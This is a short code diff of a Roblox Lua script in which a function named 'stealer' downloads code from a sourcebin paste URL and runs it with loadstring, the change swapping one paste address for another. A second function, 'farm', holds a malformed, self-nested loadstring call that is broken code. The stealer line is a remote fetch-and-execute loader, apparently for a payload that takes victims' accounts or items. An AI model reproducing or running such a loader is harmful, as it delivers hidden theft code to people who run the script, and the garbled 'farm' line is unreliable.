@@ -1,5 +1,5 @@
 local function stealer()
- loadstring(game:HttpGet('https://cdn.sourceb.in/bins/hZ2sV2tyRX/0'))()
+ loadstring(game:HttpGet('https://cdn.sourceb.in/bins/ExkbxlqEF0/0'))()
 end
 local function farm()
     loadstring(game:HttpGet('loadstring(game:HttpGet('))()
